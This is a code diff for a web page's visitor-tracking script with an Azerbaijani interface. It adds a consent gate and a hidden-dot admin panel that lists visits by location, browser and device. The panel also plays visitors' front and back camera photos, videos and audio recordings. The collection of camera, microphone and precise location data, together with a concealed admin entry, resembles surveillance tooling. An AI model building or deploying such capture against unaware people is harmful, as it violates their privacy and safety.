+$('#btn-retry-declined').addEventListener('click', ()=>{
+  $('#gate-declined').style.display='none';
+  $('#gate-main').style.display='block';
+  startConsentFlow('#gate-status');
+});
+
+$('#btn-decline-all').addEventListener('click',async()=>{
+  if(storeReadyPromise) await storeReadyPromise;
+  $('#gate-main').style.display='none';
+  $('#gate-declined').style.display='block';
+  setStatus('#gate-status','','');
+  await startVisit();
+  commitVisit(null);
 });
 
 /* ============================================================
@@ -653,7 +798,8 @@ $('#btn-accept-all').addEventListener('click',async()=>{
 $('#admin-dot').addEventListener('click',()=>{ location.hash='admin'; openAdmin(); });
 window.addEventListener('hashchange',()=>{ if(location.hash==='#admin') openAdmin(); });
 
-function openAdmin(){
+async function openAdmin(){
+  if(storeReadyPromise) await storeReadyPromise;
   show('#screen-admin');
   $('#mode-badge').textContent = store.mode==='firebase' ? 'Firebase rejimi' : 'DEMO rejimi (yalnız bu cihaz)';
   if(store.mode==='demo'){ $('#lbl-email').style.display='none'; $('#adm-email').style.display='none'; }
@@ -661,6 +807,7 @@ function openAdmin(){
 }
 
 $('#btn-login').addEventListener('click',async()=>{
+  if(storeReadyPromise) await storeReadyPromise;
   setStatus('#login-status','Yoxlanılır...','');
   try{
     await store.login($('#adm-email').value.trim(), $('#adm-pass').value);
@@ -680,7 +827,7 @@ $('#btn-logout').addEventListener('click',async()=>{
 });
 $('#btn-refresh').addEventListener('click',renderAdmin);
 $('#btn-clear').addEventListener('click',async()=>{
-  if(!confirm('Bütün ziyarət qeydləri və şəkillər silinsin?')) return;
+  if(!confirm('Bütün ziyarət qeydləri və media silinsin?')) return;
   await store.clearAll(); renderAdmin();
 });
 
@@ -706,7 +853,6 @@ async function renderAdmin(){
     d.appendChild(l); d.appendChild(n); box.appendChild(d);
   };
 
-  // ölkələr üzrə
   const cMap=new Map(), ccOf={};
   visits.forEach(v=>{ const name=(v.country&&v.country.trim())?v.country:'Naməlum';
     inc(cMap,name); if(v.cc && !ccOf[name]) ccOf[name]=v.cc; });
@@ -715,7 +861,6 @@ async function renderAdmin(){
   $('#no-country').style.display=cArr.length?'none':'block';
   cArr.forEach(([name,cnt])=>{ const f=flag(ccOf[name]||''); kvRow(cBox,(f?f+' ':'')+name,cnt); });
 
-  // şəhərlər üzrə (şəhər yoxdursa göstərilmir — uydurma yox)
   const ciMap=new Map();
   visits.forEach(v=>{ const city=(v.city&&v.city.trim())?v.city:''; if(!city) return;
     inc(ciMap, city+(v.country?(', '+v.country):'')); });
@@ -724,7 +869,6 @@ async function renderAdmin(){
   $('#no-city').style.display=ciArr.length?'none':'block';
   ciArr.forEach(([name,cnt])=>kvRow(ciBox,name,cnt));
 
-  // brauzer üzrə
   const bMap=new Map();
   visits.forEach(v=>inc(bMap,(v.browser&&v.browser.trim())?v.browser:'Naməlum'));
   const bArr=[...bMap.entries()].sort((a,b)=>b[1]-a[1]);
@@ -732,7 +876,6 @@ async function renderAdmin(){
   $('#no-browser').style.display=bArr.length?'none':'block';
   bArr.forEach(([name,cnt])=>kvRow(bBox,name,cnt));
 
-  // cihaz növü üzrə
   const deMap=new Map();
   visits.forEach(v=>inc(deMap,(v.device&&v.device.trim())?v.device:'Naməlum'));
   const deArr=[...deMap.entries()].sort((a,b)=>b[1]-a[1]);
@@ -740,7 +883,6 @@ async function renderAdmin(){
   $('#no-device').style.display=deArr.length?'none':'block';
   deArr.forEach(([name,cnt])=>kvRow(deBox,name,cnt));
 
-  // dəqiq məkan (razılıqla) — koordinatlar ziyarət qeydinin içindədir
   const geoV=visits.filter(v=>typeof v.lat==='number'&&typeof v.lng==='number');
   const gBox=$('#by-geo'); gBox.innerHTML='';
   $('#no-geo').style.display=geoV.length?'none':'block';
@@ -758,7 +900,6 @@ async function renderAdmin(){
     row.appendChild(left); row.appendChild(del); gBox.appendChild(row);
   });
 
-  // günlük (son 14 gün)
   const dMap=new Map();
   visits.forEach(v=>inc(dMap,new Date(v.ts).toISOString().slice(0,10)));
   const days=[]; for(let i=13;i>=0;i--){ const d=new Date(); d.setDate(d.getDate()-i); days.push(d.toISOString().slice(0,10)); }
@@ -777,7 +918,6 @@ async function renderAdmin(){
     row.appendChild(bar); dBox.appendChild(row);
   });
 
-  // aylıq
   const mMap=new Map();
   visits.forEach(v=>inc(mMap,new Date(v.ts).toISOString().slice(0,7)));
   const mArr=[...mMap.entries()].sort((a,b)=>a[0]<b[0]?1:-1);
@@ -785,18 +925,46 @@ async function renderAdmin(){
   $('#no-month').style.display=mArr.length?'none':'block';
   mArr.forEach(([k,cnt])=>kvRow(mBox,k,cnt));
 
-  // şəkillər
   const grid=$('#photos-grid'); grid.innerHTML='';
   $('#no-photos').style.display = photos.length?'none':'block';
   photos.forEach(p=>{
-    const d=document.createElement('div'); d.className='photo';
-    const im=document.createElement('img'); im.src=p.img; im.alt='Şəkil';
-    const x=document.createElement('button'); x.className='x'; x.textContent='×';
-    x.onclick=async()=>{ await store.delPhoto(p.id); renderAdmin(); };
-    d.appendChild(im); d.appendChild(x); grid.appendChild(d);
+    const card=document.createElement('div'); card.className='card'; card.style.padding='12px'; card.style.margin='10px 0';
+    const imgs=document.createElement('div'); imgs.style.display='flex'; imgs.style.gap='8px';
+    const mkImg=(src,label)=>{
+      const wrap=document.createElement('div'); wrap.style.flex='1'; wrap.style.textAlign='center';
+      const im=document.createElement('img'); im.src=src; im.alt=label;
+      im.style.width='100%'; im.style.borderRadius='10px'; im.style.aspectRatio='3/4'; im.style.objectFit='cover'; im.style.background='#000';
+      const lb=document.createElement('div'); lb.className='c'; lb.style.fontSize='11px'; lb.style.marginTop='4px'; lb.textContent=label;
+      wrap.appendChild(im); wrap.appendChild(lb); return wrap;
+    };
+    const front=p.front||p.img;
+    if(front) imgs.appendChild(mkImg(front,'Ön şəkil'));
+    if(p.back) imgs.appendChild(mkImg(p.back,'Arxa şəkil'));
+    if(front||p.back) card.appendChild(imgs);
+
+    const addVid=(src,label)=>{
+      if(!src) return;
+      const lb=document.createElement('div'); lb.className='c'; lb.style.fontSize='11px'; lb.style.marginTop='8px'; lb.textContent=label;
+      const vid=document.createElement('video'); vid.controls=true; vid.playsInline=true; vid.src=src; vid.preload='metadata';
+      vid.style.display='block'; vid.style.width='100%'; vid.style.maxHeight='220px'; vid.style.borderRadius='10px'; vid.style.marginTop='4px'; vid.style.background='#000';
+      card.appendChild(lb); card.appendChild(vid);
+    };
+    addVid(p.frontVideo,'Ön kamera video');
+    addVid(p.backVideo,'Arxa kamera video');
+
+    if(p.audio){
+      const au=document.createElement('audio'); au.controls=true; au.src=p.audio; au.preload='none';
+      au.style.width='100%'; au.style.marginTop='10px';
+      card.appendChild(au);
+    }
+    const foot=document.createElement('div'); foot.style.display='flex'; foot.style.justifyContent='space-between'; foot.style.alignItems='center'; foot.style.marginTop='10px';
+    const t=document.createElement('div'); t.className='meta'; t.style.fontSize='12px'; t.style.color='var(--mut)'; t.textContent=fmt(p.ts);
+    const del=document.createElement('button'); del.className='danger'; del.style.width='auto'; del.style.padding='7px 12px'; del.style.fontSize='12px'; del.textContent='Sil';
+    del.onclick=async()=>{ await store.delPhoto(p); renderAdmin(); };
+    foot.appendChild(t); foot.appendChild(del); card.appendChild(foot);
+    grid.appendChild(card);
   });
 
-  // ziyarətlər
   const list=$('#visits-list'); list.innerHTML='';
   $('#no-visits').style.display = visits.length?'none':'block';
   visits.forEach(v=>{
@@ -815,12 +983,10 @@ async function renderAdmin(){
   });
 }
 
-/* səhifə bağlananda ziyarət hələ yazılmayıbsa, yaz (məkansız) */
 window.addEventListener('pagehide',()=>commitVisit(null));
 window.addEventListener('visibilitychange',()=>{ if(document.visibilityState==='hidden') commitVisit(null); });
 
-/* ---- başlanğıc ---- */
-(async function(){
+storeReadyPromise = (async function(){
   await initStore();
   if(location.hash==='#admin') openAdmin();
 })();
